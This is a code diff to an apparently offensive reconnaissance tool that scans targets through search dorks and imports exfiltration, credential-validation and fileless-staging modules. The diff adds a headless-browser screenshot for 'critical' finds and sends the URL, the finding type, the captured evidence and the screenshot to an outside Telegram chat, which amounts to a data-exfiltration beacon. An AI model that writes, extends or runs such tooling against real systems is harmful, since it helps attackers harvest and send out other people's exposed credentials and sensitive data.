@@ -30,6 +30,7 @@ from core.exfil import ExfiltrationEngine
 from core.validator import CredentialValidator
 from core.operations import RedTeamOperations
 from core.stager import FilelessStager
+from core.snapshotter import HeadlessSnapshotter
 
 # --- DEPENDENCY CHECK ---
 try:
@@ -156,15 +157,19 @@ def execute_intelligence_engine(final_dork, category, target_domain, logger):
                 color = T.RED if risk == "CRITICAL" else T.YELLOW
                 logger.log(c(f"        └── {prefix} {f_type} — {evidence}", color, T.BOLD))
 
-                # --- INSTANT REAL-TIME TELEGRAM BEACON FOR CRITICAL FINDS ---
+                # --- INSTANT REAL-TIME TELEGRAM BEACON & HEADLESS SNAPSHOT FOR CRITICAL FINDS ---
                 if risk == "CRITICAL":
-                    alert_payload = f"🚨 *CRITICAL ASSET CAPTURED* 🚨\nTarget: `{url}`\nType: `{f_type}`\nData: `{evidence}`"
+                    logger.log(c(f"        └── [ 📸 AUTO-SNAPSHOT ] Spawning headless browser for visual capture...", T.CYAN))
+                    screenshot_file = HeadlessSnapshotter.capture_target_screenshot(url)
+                    
                     if os.getenv("TELEGRAM_BOT_TOKEN") and os.getenv("TELEGRAM_CHAT_ID"):
                         try:
+                            alert_payload = f"🚨 *AUTOMATED RECON CAPTURE* 🚨\nTarget: `{url}`\nType: `{f_type}`\nData: `{evidence}`"
                             ExfiltrationEngine.dispatch_telegram(
                                 os.getenv("TELEGRAM_BOT_TOKEN"),
                                 os.getenv("TELEGRAM_CHAT_ID"),
-                                alert_payload
+                                alert_payload,
+                                document_path=screenshot_file
                             )
                         except Exception:
                             pass
@@ -282,4 +287,3 @@ def run_cli():
 
 if __name__ == "__main__":
     run_cli()
-
